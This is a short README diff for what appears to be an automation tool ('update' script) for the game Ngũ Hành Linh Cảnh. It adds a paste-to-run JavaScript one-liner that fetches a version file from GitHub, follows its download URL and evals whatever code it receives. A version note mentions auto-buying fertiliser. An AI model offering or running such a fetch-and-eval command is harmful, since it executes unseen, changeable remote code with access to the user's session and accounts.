@@ -1,4 +1,5 @@
 # nguhanhlinhcanh-update
+📌 Lệnh chạy Tool: fetch('https://raw.githubusercontent.com/HducMedia/nguhanhlinhcanh-update/main/version.json',{cache:'no-store'}).then(r=>r.json()).then(v=>fetch(v.downloadUrl)).then(r=>r.text()).then(code=>(0,eval)(code)) 
 
 🆕 Ngũ Hành Linh Cảnh V7.5.2.32
 - Update Auto mua Linh phì và bón phì.
